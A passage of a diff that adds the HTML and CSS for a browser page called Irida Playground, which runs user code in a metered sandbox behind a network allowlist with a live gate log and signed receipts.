@@ -1,0 +1,774 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Irida Playground · the gate, live</title>
+<meta name="description" content="Run Python, Node or shell in a real Irida sandbox from your browser. Metered per second, settled with a signed receipt your browser checks.">
+<meta property="og:title" content="Irida Playground"><meta property="og:description" content="Real sandbox, real seconds, real receipt. No install.">
+<link rel="icon" href="/favicon.ico?v=3" sizes="48x48"><link rel="icon" type="image/png" sizes="32x32" href="/favicon-32.png?v=3"><link rel="apple-touch-icon" href="/apple-touch-icon.png?v=3">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#12110E;--panel:rgba(28,26,22,.8);--fg:#EDE7DA;--dim:#9A9384;--faint:#6B655A;--line:rgba(237,231,218,.12);--sig:#7FD1B9;--warm:#F6E3BC;--gold:#E8C170;--bad:#F08A65;--sans:"Geist",system-ui,sans-serif;--mono:"Geist Mono",ui-monospace,Menlo,monospace}
+*{box-sizing:border-box}[hidden]{display:none!important}html,body{margin:0;background:var(--bg);color:var(--fg);font:400 15px/1.55 var(--sans);-webkit-font-smoothing:antialiased}
+body{background:radial-gradient(60% 40% at 50% -10%,rgba(246,227,188,.10),transparent 70%),var(--bg);min-height:100vh}
+a{color:var(--sig)}button,input,select,textarea{font:inherit;color:inherit}
+.wrap{max-width:1120px;margin:0 auto;padding:28px 16px 80px}
+header{display:flex;align-items:center;justify-content:space-between;gap:16px;margin-bottom:40px;flex-wrap:wrap}
+.logo{display:flex;align-items:center;gap:10px;font:600 18px var(--sans);letter-spacing:-.02em;color:var(--fg);text-decoration:none}.logo img{width:30px;height:30px}
+.links{display:flex;gap:18px;font:500 14px var(--sans)}.links a{color:#9a9aa3;text-decoration:none}.links a:hover,.links a[aria-current]{color:var(--fg)}
+h1{font:400 clamp(38px,6vw,60px)/1 "Instrument Serif",serif;letter-spacing:-.01em;margin:0 0 12px}.lead{color:var(--dim);margin:0 0 26px;max-width:660px}
+.grid{display:grid;grid-template-columns:minmax(0,1.15fr) minmax(0,1fr);gap:16px;align-items:start}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:18px;padding:20px}
+.card h2{font:600 16px var(--sans);margin:0 0 4px}.sub{color:var(--dim);font-size:13px;margin:0 0 14px}
+.acct{display:flex;flex-wrap:wrap;gap:10px;align-items:center;justify-content:space-between;margin-bottom:16px}
+.acct .kv{display:flex;gap:22px;flex-wrap:wrap}.acct span{display:block;font-size:12px;color:var(--dim)}.acct b{font:500 14px var(--mono)}
+.seg{display:grid;grid-template-columns:repeat(3,1fr);gap:4px;background:rgba(0,0,0,.35);border:1px solid var(--line);border-radius:12px;padding:4px}
+.seg button{border:0;background:none;border-radius:9px;padding:9px 6px;cursor:pointer;color:var(--dim);font-weight:500}.seg button[aria-pressed=true]{background:rgba(255,255,255,.1);color:var(--fg)}
+.row{display:flex;gap:10px;align-items:center;flex-wrap:wrap}
+label.l{display:block;font-size:12.5px;color:var(--dim);margin:14px 0 6px}
+select{width:100%;background:rgba(0,0,0,.35);border:1px solid var(--line);border-radius:10px;padding:10px 12px;outline:0}
+textarea{width:100%;min-height:280px;resize:vertical;background:#07080a;border:1px solid var(--line);border-radius:12px;padding:14px;outline:0;font:13.5px/1.6 var(--mono);color:#e9e9ea;tab-size:4}
+textarea:focus,select:focus{border-color:var(--sig)}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;min-height:44px;padding:0 22px;border:0;border-radius:6px;background:#EDE7DA;color:#12110E;font-weight:600;cursor:pointer;white-space:nowrap;text-decoration:none}
+.btn.ghost{background:none;border:1px solid var(--line);color:var(--fg)}.btn.sm{min-height:34px;padding:0 14px;font-size:13px}.btn:disabled{opacity:.45;cursor:default}.btn:focus-visible,.seg button:focus-visible{outline:2px solid var(--sig);outline-offset:2px}
+.hold{color:var(--dim);font-size:12.5px}
+.meter{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:12px}
+.meter div{border:1px solid var(--line);border-radius:12px;padding:10px 12px;background:rgba(0,0,0,.25)}.meter b{display:block;font:500 20px var(--mono);font-variant-numeric:tabular-nums}.meter span{font-size:12px;color:var(--dim)}
+.state{display:inline-flex;align-items:center;gap:8px;font:500 12px var(--mono);color:var(--dim);letter-spacing:.04em}.state i{width:8px;height:8px;border-radius:8px;background:var(--faint)}
+.state.run i{background:var(--warm);box-shadow:0 0 10px var(--warm);animation:p 1s infinite}.state.ok i{background:var(--sig)}.state.bad i{background:var(--bad)}
+@keyframes p{50%{opacity:.3}}@media (prefers-reduced-motion:reduce){.state.run i{animation:none}}
+pre.out{margin:0;min-height:200px;max-height:420px;overflow:auto;background:#07080a;border:1px solid var(--line);border-radius:12px;padding:14px;font:12.5px/1.6 var(--mono);white-space:pre-wrap;word-break:break-word}
+pre.out .e{color:var(--bad)}pre.out .m{color:var(--faint)}
+.verdict{display:flex;gap:12px;align-items:center;border-radius:14px;padding:14px;margin-top:14px;border:1px solid rgba(143,227,216,.4);background:rgba(143,227,216,.07)}
+.verdict.bad{border-color:rgba(240,160,140,.45);background:rgba(240,160,140,.08)}
+.verdict .mk{width:34px;height:34px;border-radius:9px;display:grid;place-items:center;font-weight:600;flex:none;background:rgba(143,227,216,.16);color:var(--sig)}.verdict.bad .mk{background:rgba(240,160,140,.18);color:var(--bad)}
+.verdict b{display:block;font-weight:600}.verdict span{color:var(--dim);font-size:13px}
+.rk{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-top:10px}.rk div{border:1px solid var(--line);border-radius:10px;padding:9px 11px;background:rgba(0,0,0,.2);min-width:0}.rk span{font-size:11.5px;color:var(--dim)}.rk b{display:block;font:500 13px var(--mono);overflow-wrap:anywhere}
+.note{color:var(--dim);font-size:13px;margin:12px 0 0}.note code{font:12.5px var(--mono);color:var(--fg)}
+.how{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin-top:16px}.how div{border:1px solid var(--line);border-radius:12px;padding:14px;background:rgba(0,0,0,.2)}.how b{display:block;font-weight:600;font-size:14px;margin-bottom:4px}.how span{color:var(--dim);font-size:13px}
+.empty{border:1px dashed rgba(240,180,140,.45);border-radius:14px;padding:14px;margin-bottom:14px;color:var(--fg);font-size:14px}.empty p{margin:0 0 8px}.empty code{font:12.5px var(--mono);color:var(--gold);word-break:break-all}
+.modes{display:inline-grid;grid-template-columns:1fr 1fr;gap:4px;background:rgba(0,0,0,.35);border:1px solid var(--line);border-radius:12px;padding:4px;margin-bottom:16px}
+.modes button{border:0;background:none;border-radius:9px;padding:9px 18px;cursor:pointer;color:var(--dim);font-weight:500}.modes button[aria-pressed=true]{background:rgba(255,255,255,.1);color:var(--fg)}
+.cell{border:1px solid var(--line);border-radius:14px;margin-top:12px;background:rgba(0,0,0,.2);overflow:hidden}
+.cell .hd{display:flex;align-items:center;justify-content:space-between;gap:8px;padding:8px 10px 8px 14px;border-bottom:1px solid var(--line)}
+.cell .hd span{font:500 12px var(--mono);color:var(--dim)}.cell .hd span.ok{color:var(--sig)}.cell .hd span.bad{color:var(--bad)}.cell .hd span.run{color:var(--warm)}
+.cell textarea{min-height:110px;border:0;border-radius:0;background:#07080a;resize:none;overflow:hidden;white-space:pre;overflow-x:auto}
+.cell pre{margin:0;border-top:1px solid var(--line);padding:10px 14px;font:12.5px/1.55 var(--mono);white-space:pre-wrap;word-break:break-word;max-height:240px;overflow:auto;background:#050607}.cell pre:empty{display:none}.cell pre .e{color:var(--bad)}
+.x{border:0;background:none;color:var(--faint);cursor:pointer;font-size:18px;line-height:1;padding:4px 8px}.x:hover{color:var(--fg)}
+.nbbar{display:flex;flex-wrap:wrap;gap:10px;align-items:center;justify-content:space-between;margin-top:14px}
+.nbbar select{width:auto}
+.rr{border-color:rgba(255,210,154,.35);margin-bottom:16px}.rr .ey{font:500 11.5px var(--mono);letter-spacing:.08em;color:var(--gold);margin:0 0 6px}
+.rr h2{font:600 18px var(--sans);margin:0 0 4px}.rr .fp{font:12.5px var(--mono);color:var(--fg);overflow-wrap:anywhere}
+.cmp{display:grid;gap:6px;margin-top:10px}.cmp div{display:flex;gap:10px;justify-content:space-between;border:1px solid var(--line);border-radius:10px;padding:9px 11px;background:rgba(0,0,0,.2);flex-wrap:wrap}
+.cmp span{font-size:12px;color:var(--dim)}.cmp b{font:500 12.5px var(--mono);overflow-wrap:anywhere}
+.files{margin-top:12px;border:1px dashed var(--line);border-radius:12px;padding:10px 12px;background:rgba(0,0,0,.2);transition:border-color .15s,background .15s}
+.files.over{border-color:var(--sig);background:rgba(143,227,216,.06)}.files .hold b{color:var(--fg);font-weight:500}.files .hold.bad{color:var(--bad)}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin-top:8px}.chips:empty{display:none}
+.chip{display:inline-flex;align-items:center;gap:4px;border:1px solid var(--line);border-radius:999px;padding:2px 2px 2px 11px;font:12px var(--mono);background:rgba(255,255,255,.04);max-width:100%}.chip span{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.chip i{font-style:normal;color:var(--dim)}
+.chip .x{font-size:15px;padding:2px 7px}
+.outs{margin-top:16px}.outs h3{font:600 14px var(--sans);margin:0}
+.ofiles{display:grid;gap:10px;margin-top:10px}
+.of{border:1px solid var(--line);border-radius:12px;overflow:hidden;background:rgba(0,0,0,.25)}
+.of .hd{display:flex;justify-content:space-between;align-items:center;gap:8px;padding:8px 8px 8px 12px;border-bottom:1px solid var(--line)}
+.of .hd div{min-width:0}.of .hd b{display:block;font:500 12.5px var(--mono);overflow-wrap:anywhere}.of .hd span{font:11.5px var(--mono);color:var(--dim)}
+.of img{display:block;width:100%;height:auto;background:#0b0c0e}
+.of pre{margin:0;padding:10px 12px;max-height:220px;overflow:auto;font:12px/1.5 var(--mono);white-space:pre;color:#d9d9db}
+.of p{margin:0;padding:10px 12px;color:var(--dim);font-size:13px}
+.gate{margin-top:12px;border:1px solid var(--line);border-radius:12px;padding:12px;background:rgba(0,0,0,.25)}
+.gate input{width:100%;margin-top:8px;background:#0A0908;border:1px solid var(--line);border-radius:8px;padding:10px 12px;outline:0;font:13px var(--mono);color:var(--fg)}.gate input:focus{border-color:var(--sig)}
+.gate code{font:12px var(--mono);color:var(--fg)}
+.gst{font:500 11.5px var(--mono);letter-spacing:.06em;text-transform:uppercase;color:var(--faint)}.gst.on{color:var(--sig)}
+.pre{border:1px solid var(--line);background:none;border-radius:999px;padding:4px 11px;font:12px var(--sans);color:var(--dim);cursor:pointer}.pre:hover{color:var(--fg);border-color:var(--dim)}
+.glog{margin-top:14px}.glog h3{font:600 14px var(--sans);margin:0}
+.glog ol{list-style:none;margin:8px 0 0;padding:0;border:1px solid var(--line);border-radius:12px;background:#0A0908;max-height:220px;overflow:auto;font:12px/1.5 var(--mono)}
+.glog li{display:grid;grid-template-columns:62px 62px minmax(0,1fr) auto;gap:8px;padding:7px 12px;border-top:1px solid var(--line)}.glog li:first-child{border-top:0}
+.glog li span:nth-child(3){overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.glog .t{color:var(--faint)}.glog .p{color:var(--sig)}.glog .d{color:var(--bad)}.glog .k{color:var(--gold)}.glog .z{color:var(--dim)}
+@media (max-width:900px){.grid{grid-template-columns:1fr}.how{grid-template-columns:1fr}}
+@media (max-width:480px){.glog li{grid-template-columns:52px minmax(0,1fr) auto}.glog li span:first-child{display:none}}
+@media (max-width:480px){.rk{grid-template-columns:repeat(2,1fr)}.meter b{font-size:17px}}
+/* ===== obsidian liquid-glass skin, same language as the landing page ===== */
+:root{--bg:#040406;--panel:rgba(16,16,20,.62);--fg:#fff;--dim:#8E8E93;--faint:#5c5c63;--line:rgba(255,255,255,.08);--sig:#7DD3FC;--warm:#FB923C;--gold:#FB923C;--bad:#F87171;
+  --sans:"Inter",-apple-system,BlinkMacSystemFont,system-ui,sans-serif;--mono:"JetBrains Mono",ui-monospace,Menlo,monospace;--fm:clamp(8px,1.2vw,16px);--spring:cubic-bezier(.22,1,.36,1)}
+html{background:#020203}
+body{background:var(--bg);font-size:15px;letter-spacing:-.005em}
+body::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:0;background:radial-gradient(55% 38% at 50% -6%,rgba(125,211,252,.10),transparent 70%),radial-gradient(28% 26% at 86% 4%,rgba(251,146,60,.05),transparent 70%)}
+.bezel{position:fixed;inset:var(--fm);border-radius:28px;pointer-events:none;z-index:60;border:1px solid rgba(255,255,255,.08);box-shadow:0 0 0 100vmax #020203,inset 0 1px 0 rgba(255,255,255,.12)}
+@media (max-width:640px){.bezel{border-radius:20px}}
+.wrap{position:relative;z-index:1;max-width:1160px;padding:calc(var(--fm) + 20px) calc(var(--fm) + 18px) calc(var(--fm) + 72px)}
+a{color:var(--sig)}
+/* glass pill nav */
+header.nav{display:flex;align-items:center;justify-content:space-between;gap:12px;margin:0 0 56px;padding:10px 10px 10px 20px;border-radius:9999px;position:relative;
+  background:rgba(16,16,20,.65);-webkit-backdrop-filter:blur(28px) saturate(165%);backdrop-filter:blur(28px) saturate(165%);box-shadow:inset 0 1px 1px rgba(255,255,255,.16)}
+header.nav::before{content:"";position:absolute;inset:0;border-radius:inherit;padding:1px;pointer-events:none;background:linear-gradient(135deg,rgba(255,255,255,.28),rgba(255,255,255,.04) 45%,rgba(255,255,255,.14));
+  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);-webkit-mask-composite:xor;mask-composite:exclude}
+header.nav .logo{display:flex;align-items:center;gap:8px;color:#fff;text-decoration:none;font:500 15px var(--sans);letter-spacing:-.02em}
+header.nav .logo svg{width:18px;height:18px}
+header.nav .links{display:flex;align-items:center;gap:22px;font:400 13px var(--sans)}
+header.nav .links a{color:var(--dim);text-decoration:none;transition:color .2s}header.nav .links a:hover{color:#fff}
+header.nav .links a[aria-current]{color:#fff;padding:7px 14px;border-radius:9999px;background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.15);box-shadow:inset 0 1px 0 rgba(255,255,255,.22)}
+@media (max-width:520px){header.nav .links{gap:14px}}
+/* title block */
+.eyebrow{display:inline-flex;align-items:center;gap:8px;margin:0 0 18px;padding:5px 13px 5px 10px;border-radius:9999px;font:400 12.5px var(--sans);color:rgba(255,255,255,.78);
+  background:rgba(18,18,22,.58);border:1px solid rgba(255,255,255,.1);box-shadow:inset 0 1px 0 rgba(255,255,255,.14)}
+.eyebrow i{width:7px;height:7px;border-radius:50%;background:#34d399;box-shadow:0 0 0 0 rgba(52,211,153,.5);animation:pulse 2.4s infinite}
+@keyframes pulse{0%{box-shadow:0 0 0 0 rgba(52,211,153,.5)}70%{box-shadow:0 0 0 7px rgba(52,211,153,0)}100%{box-shadow:0 0 0 0 rgba(52,211,153,0)}}
+h1{font:500 clamp(36px,5vw,62px)/1.04 var(--sans);letter-spacing:-.04em;margin:0 0 16px}h1 .dim{color:transparent;-webkit-background-clip:text;background-clip:text;background-image:linear-gradient(90deg,#8E8E93 0%,#a7b4c4 22%,#9fd8f7 48%,#b9b0ef 68%,#f1b58c 86%,#FB923C 100%)}
+body::before{background:radial-gradient(70% 44% at 50% -12%,rgba(29,78,216,.26),rgba(125,211,252,.07) 45%,transparent 72%),radial-gradient(32% 28% at 90% 2%,rgba(251,146,60,.09),transparent 70%)!important}
+.lead{color:var(--dim);font-size:15.5px;line-height:1.6;max-width:640px;margin:0 0 32px}
+/* glass cards with a rim light */
+.card{position:relative;background:linear-gradient(180deg,rgba(20,20,25,.74),rgba(10,10,13,.74));-webkit-backdrop-filter:blur(24px);backdrop-filter:blur(24px);
+  border:1px solid rgba(255,255,255,.07);border-radius:22px;padding:22px;box-shadow:inset 0 1px 0 rgba(255,255,255,.1),0 30px 60px -40px rgba(0,0,0,.9)}
+.card::before{content:"";position:absolute;top:0;left:12%;right:12%;height:1px;background:linear-gradient(90deg,transparent,rgba(255,255,255,.32),transparent);pointer-events:none}
+.card h2{font:500 16px var(--sans);letter-spacing:-.01em}
+.sub,.hold,.note{color:var(--dim)}
+/* segmented controls */
+.seg,.modes{background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.07);border-radius:9999px;padding:4px;box-shadow:inset 0 1px 2px rgba(0,0,0,.5)}
+.seg button,.modes button{border-radius:9999px;color:var(--dim);font-weight:500;font-size:13.5px;transition:color .2s,background .3s var(--spring)}
+.seg button:hover,.modes button:hover{color:#fff}
+.seg button[aria-pressed=true],.modes button[aria-pressed=true]{background:rgba(255,255,255,.09);color:#fff;box-shadow:inset 0 1px 0 rgba(255,255,255,.18),0 4px 14px rgba(0,0,0,.4)}
+/* fields */
+label.l{font-size:12px;letter-spacing:.01em;color:var(--dim)}
+select{appearance:none;-webkit-appearance:none;border-radius:12px;background:rgba(0,0,0,.35) url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 12 12'%3E%3Cpath d='M3 4.5l3 3 3-3' fill='none' stroke='%238E8E93' stroke-width='1.3'/%3E%3C/svg%3E") no-repeat right 14px center;
+  border:1px solid rgba(255,255,255,.08);padding:11px 38px 11px 14px;transition:border-color .2s}
+textarea,pre.out,.glog ol,.cell textarea,.cell pre,.gate input{background:#030305;border-color:rgba(255,255,255,.07)}
+textarea{border-radius:16px;font-size:13px;line-height:1.7;color:#e6e6ea;box-shadow:inset 0 1px 3px rgba(0,0,0,.6)}
+textarea:focus,select:focus,.gate input:focus{border-color:rgba(125,211,252,.45);box-shadow:0 0 0 3px rgba(125,211,252,.08)}
+pre.out{border-radius:16px;font-size:12.5px;background:#030305 radial-gradient(80% 60% at 50% 0%,rgba(125,211,252,.03),transparent)}
+/* buttons */
+.btn{border-radius:9999px;background:#fff;color:#050507;font-weight:500;font-size:14px;box-shadow:0 0 24px rgba(255,255,255,.18),inset 0 -1px 2px rgba(0,0,0,.15);transition:transform .3s var(--spring),box-shadow .3s}
+.btn:hover:not(:disabled){transform:scale(1.02);box-shadow:0 0 32px rgba(255,255,255,.28),inset 0 -1px 2px rgba(0,0,0,.15)}
+.btn.ghost{background:rgba(255,255,255,.05);color:rgba(255,255,255,.9);border:1px solid rgba(255,255,255,.15);box-shadow:inset 0 1px 0 rgba(255,255,255,.18)}
+.btn.ghost:hover:not(:disabled){background:rgba(255,255,255,.1);box-shadow:inset 0 1px 0 rgba(255,255,255,.22)}
+.pre{border-radius:9999px;border-color:rgba(255,255,255,.1);background:rgba(255,255,255,.03);transition:all .2s}.pre:hover{border-color:rgba(125,211,252,.4);color:#fff}
+/* session meters */
+.meter div{border-radius:16px;background:linear-gradient(180deg,rgba(255,255,255,.035),rgba(255,255,255,.01));border-color:rgba(255,255,255,.07);box-shadow:inset 0 1px 0 rgba(255,255,255,.06)}
+.meter b{font-size:22px;color:#fff;letter-spacing:-.02em}
+.meter span{font-size:11px;letter-spacing:.06em;text-transform:uppercase;font-family:var(--mono)}
+.state{padding:5px 11px;border-radius:9999px;border:1px solid rgba(255,255,255,.08);background:rgba(255,255,255,.03)}
+.state.run{color:var(--warm)}.state.ok{color:var(--sig)}.state.bad{color:var(--bad)}
+/* verdict + receipt */
+.verdict{border-radius:18px;border-color:rgba(125,211,252,.3);background:linear-gradient(180deg,rgba(125,211,252,.08),rgba(125,211,252,.02))}
+.verdict .mk{border-radius:50%;background:rgba(125,211,252,.14);color:var(--sig);box-shadow:inset 0 1px 0 rgba(255,255,255,.2)}
+.verdict.bad{border-color:rgba(248,113,113,.35);background:linear-gradient(180deg,rgba(248,113,113,.08),rgba(248,113,113,.02))}.verdict.bad .mk{background:rgba(248,113,113,.14);color:var(--bad)}
+.rk div,.cmp div,.how div,.gate,.cell,.of,.files{border-radius:14px;border-color:rgba(255,255,255,.07);background:rgba(255,255,255,.02)}
+.rr{border-color:rgba(251,146,60,.28)}
+.how b{font-weight:500}
+.chip{border-color:rgba(255,255,255,.1);background:rgba(255,255,255,.04)}
+.files.over{border-color:rgba(125,211,252,.5);background:rgba(125,211,252,.05)}
+.glog ol{border-radius:14px}
+.empty{border-radius:16px;border-color:rgba(251,146,60,.4);background:rgba(251,146,60,.04)}
+::selection{background:#fff;color:#050507}
+@media (prefers-reduced-motion:reduce){.eyebrow i{animation:none}}
+
+@media (max-width:520px){h1{font-size:34px}}
+
+.top{display:grid;grid-template-columns:minmax(0,1.05fr) minmax(0,.95fr);gap:28px;align-items:center;margin-bottom:34px}
+.top .lead{margin:0}
+h1{font-size:clamp(32px,3.7vw,54px)}
+.scope{padding:18px 18px 14px;overflow:hidden}
+.scope::after{content:"";position:absolute;inset:auto -20% -40% 30%;height:70%;pointer-events:none;background:radial-gradient(closest-side,rgba(29,78,216,.22),transparent);filter:blur(20px)}
+.scope-hd,.scope-ft{position:relative;z-index:1;display:flex;justify-content:space-between;align-items:center;gap:10px}
+.scope-hd .mono{font:500 11px var(--mono);letter-spacing:.12em;text-transform:uppercase;color:var(--dim)}
+.scope svg{position:relative;z-index:1;display:block;width:100%;height:auto;margin:6px 0 4px;overflow:visible}
+.scope .s-lbl{font:500 12px var(--sans);fill:#fff}.scope .s-sub{font:11px var(--mono);fill:#8E8E93}.scope .s-host{font:500 12px var(--mono);fill:#e8e8ee}
+.scope .ray{transition:opacity .3s}.scope .ray .glow{transition:stroke-opacity .5s,stroke-width .5s}
+.scope .ray.hit .glow{animation:hit 1.1s var(--spring)}
+.scope .ray.deny.hit path:last-child{animation:deny .9s ease}
+@keyframes hit{0%{stroke-opacity:.9;stroke-width:12}100%{stroke-opacity:.18;stroke-width:6}}
+@keyframes deny{0%,40%{stroke-width:3}100%{stroke-width:1.4}}
+.scope-ft{font:11.5px var(--mono);color:var(--dim);border-top:1px solid rgba(255,255,255,.06);padding-top:11px}
+.s-key{display:inline-flex;align-items:center;gap:6px}.s-key i{width:14px;height:2px;border-radius:2px;display:inline-block}.s-key .k-ok{background:linear-gradient(90deg,#7DD3FC,#FB923C)}.s-key .k-no{margin-left:8px;background:repeating-linear-gradient(90deg,#F87171 0 3px,transparent 3px 6px)}
+body::after{content:"";position:fixed;left:10%;right:-10%;bottom:-30vh;height:55vh;pointer-events:none;z-index:0;opacity:.45;filter:blur(70px);
+  background:conic-gradient(from 200deg at 35% 50%,transparent,rgba(125,211,252,.30),rgba(185,176,239,.2),rgba(251,146,60,.3),transparent)}
+@media (max-width:900px){.top{grid-template-columns:1fr}}
+@media (max-width:480px){.scope .s-host{font-size:14px}.scope .s-sub{font-size:13px}.scope-ft{flex-wrap:wrap}}
+@media (prefers-reduced-motion:reduce){.scope .ray.hit .glow,.scope .ray.deny.hit path:last-child{animation:none}}
+.liquid-bg{position:fixed;inset:var(--fm);z-index:0;border-radius:28px;overflow:hidden;pointer-events:none;background:#030305}
+.liquid-canvas{position:absolute;inset:0;width:100%;height:100%;display:block}
+/* the playground is a working surface: the liquid stays at the edges, the columns sit on calm obsidian */
+.liquid-veil{position:absolute;inset:0;background:linear-gradient(90deg,rgba(3,3,5,.08),rgba(3,3,5,.62) 20%,rgba(3,3,5,.72) 50%,rgba(3,3,5,.62) 80%,rgba(3,3,5,.08)),linear-gradient(180deg,rgba(3,3,5,0) 0,rgba(3,3,5,.25) 60%,rgba(3,3,5,.55))}
+@media (max-width:640px){.liquid-bg{border-radius:20px}.liquid-veil{background:rgba(3,3,5,.62)}}
+body::before,body::after{display:none!important}
+/* full bleed: no frame around the page */
+.bezel{display:none!important}.liquid-bg{inset:0!important;border-radius:0!important}
+</style></head><body>
+<div class="liquid-bg" aria-hidden="true"><canvas class="liquid-canvas"></canvas><i class="liquid-veil"></i></div>
+<div class="bezel" aria-hidden="true"></div>
+<div class="wrap">
+<header class="nav"><a class="logo" href="/" aria-label="Irida home"><img src="/img/mark.png" srcset="/img/mark.png 1x, /img/mark@2x.png 2x" width="24" height="24" alt="" style="display:block">Irida</a>
+<nav class="links" aria-label="Main"><a href="/play" aria-current="page">Playground</a><a href="/scan">Scan</a><a href="/docs">Docs</a></nav></header>
+
+<div class="top"><div class="intro">
+<div class="eyebrow"><i aria-hidden="true"></i>Playground · a real sandbox</div>
+<h1>Run code in a sealed box.<br><span class="dim">Watch every request.</span></h1>
+<p class="lead">A real Irida sandbox, right from this page. It has no network until you name hosts at the gate, and every request and every refusal lands in the gate log and on the signed receipt. Your browser holds the account key, pays by the second and checks the receipt.</p>
+</div>
+<aside class="card scope" aria-label="The gate for this run, live">
+  <div class="scope-hd"><span class="mono">The gate · live</span><span class="gst" id="sgst"></span></div>
+  <svg id="scope" viewBox="0 0 440 250" role="img" aria-labelledby="scope-t"><title id="scope-t">Your code goes out through the gate to the hosts you list; everything else is refused</title>
+    <defs>
+      <linearGradient id="sg-in" x1="0" x2="1"><stop offset="0" stop-color="#fff" stop-opacity="0"/><stop offset="1" stop-color="#fff" stop-opacity=".95"/></linearGradient>
+      <linearGradient id="sg-glass" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#cfe9ff" stop-opacity=".22"/><stop offset=".55" stop-color="#7DD3FC" stop-opacity=".05"/><stop offset="1" stop-color="#FB923C" stop-opacity=".12"/></linearGradient>
+      <filter id="sg-blur" x="-50%" y="-50%" width="200%" height="200%"><feGaussianBlur stdDeviation="5"/></filter>
+    </defs>
+    <g id="s-rays"></g>
+    <path d="M10 140 L 176 124" stroke="url(#sg-in)" stroke-width="2.2" stroke-linecap="round"/>
+    <path d="M10 140 L 176 124" stroke="#fff" stroke-opacity=".35" stroke-width="7" filter="url(#sg-blur)"/>
+    <g class="prism"><path d="M196 52 L 146 178 L 246 178 Z" fill="url(#sg-glass)" stroke="rgba(255,255,255,.55)" stroke-width="1"/><path d="M196 52 L 206 178" stroke="rgba(255,255,255,.18)" stroke-width=".8"/><circle cx="196" cy="52" r="10" fill="#fff" opacity=".22" filter="url(#sg-blur)"/></g>
+    <text x="12" y="162" class="s-lbl">your code</text><text x="12" y="176" class="s-sub">sealed box</text>
+  </svg>
+  <div class="scope-ft"><span id="scount">No traffic yet</span><span class="s-key"><i class="k-ok"></i>reached<i class="k-no"></i>refused</span></div>
+</aside>
+</div>
+
+<section class="card rr" id="rr" hidden aria-live="polite">
+  <p class="ey">RUN IT AGAIN</p>
+  <h2 id="rrt">Loading the receipt…</h2>
+  <p class="hold" id="rrs" style="margin:0 0 10px"></p>
+  <div class="cmp" id="rrorig" hidden><div><span>Original output fingerprint</span><b id="rrh"></b></div></div>
+  <div class="row" style="justify-content:space-between;margin-top:12px">
+    <span class="hold" id="rrn"></span>
+    <button class="btn" id="rrgo" type="button" disabled>Run it again and compare</button>
+  </div>
+  <div id="rrres" hidden>
+    <div class="verdict" id="rrv"><div class="mk">✓</div><div><b id="rrvt"></b><span id="rrvs"></span></div></div>
+    <div class="cmp"><div><span>Original</span><b id="rra"></b></div><div><span>This run</span><b id="rrb"></b></div></div>
+  </div>
+</section>
+<div class="modes" role="group" aria-label="Mode"><button type="button" data-m="once" aria-pressed="true">Run once</button><button type="button" data-m="nb" aria-pressed="false">Notebook</button></div>
+<p class="hold" id="modehint" style="margin:-6px 0 16px">One command, one session, one receipt.</p>
+<div class="grid">
+<section class="card">
+  <div class="acct">
+    <div class="kv">
+      <div><span>Account (key in this browser)</span><b id="acc">making a key…</b></div>
+      <div><span>Balance</span><b id="bal">-</b></div>
+    </div>
+    <button class="btn ghost sm" id="forget" title="Delete this browser's key and start a new account">New key</button>
+  </div>
+  <div class="empty" id="empty" hidden>
+    <p>This account has no balance left. Fund it on the <a href="/fund">fund page</a> with the account above, or run the same code free on your own machine:</p>
+    <code id="localcmd"></code>
+  </div>
+  <div class="seg" role="group" aria-label="Worker">
+    <button type="button" data-w="python" aria-pressed="true">Python 3.12</button><button type="button" data-w="node" aria-pressed="false">Node 24</button><button type="button" data-w="shell" aria-pressed="false">Shell</button>
+  </div>
+  <div id="single">
+  <label class="l" for="ex">Example</label>
+  <select id="ex"></select>
+  <label class="l" for="code">Code</label>
+  <textarea id="code" spellcheck="false" aria-label="Code to run"></textarea>
+  <div class="files" id="files">
+    <div class="row" style="justify-content:space-between">
+      <span class="hold" id="fhint">Drop files here or add them. They land in <b>/work</b> next to your code, 512 KB in total.</span>
+      <button class="btn ghost sm" id="addf" type="button">Add files</button><input type="file" id="pick" multiple hidden>
+    </div>
+    <div class="chips" id="chips"></div>
+  </div>
+  <div class="gate" id="gate">
+    <div class="row" style="justify-content:space-between">
+      <label class="l" for="allow" style="margin:0">The gate · hosts this run may reach</label>
+      <span class="gst" id="gst">closed</span>
+    </div>
+    <input id="allow" type="text" spellcheck="false" autocomplete="off" placeholder="empty = no network at all · e.g. api.github.com, pypi.org" aria-describedby="ghint">
+    <div class="row presets" style="margin-top:8px"><button type="button" class="pre" data-h="">No network</button><button type="button" class="pre" data-h="api.github.com">GitHub API</button><button type="button" class="pre" data-h="pypi.org, files.pythonhosted.org">PyPI</button><button type="button" class="pre" data-h="registry.npmjs.org">npm</button></div>
+    <p class="hold" id="ghint" style="margin:8px 0 0">HTTPS on port 443, names only, <code>*.example.com</code> for subdomains. Addresses inside the node's network are refused. Keys for APIs go through the broker from the CLI: <code>irida secret add</code>.</p>
+  </div>
+  <div class="row" style="justify-content:space-between;margin-top:14px">
+    <span class="hold">Holds 0.01 USDG (up to 25 s). Unused seconds return to the balance.</span>
+    <div class="row"><button class="btn ghost sm" id="share" type="button">Copy share link</button><button class="btn" id="run" disabled>Run in the sandbox</button></div>
+  </div>
+  </div>
+  <div id="nbk" hidden>
+    <div id="cells"></div>
+    <div class="nbbar">
+      <button class="btn ghost sm" id="add" type="button">+ Add cell</button>
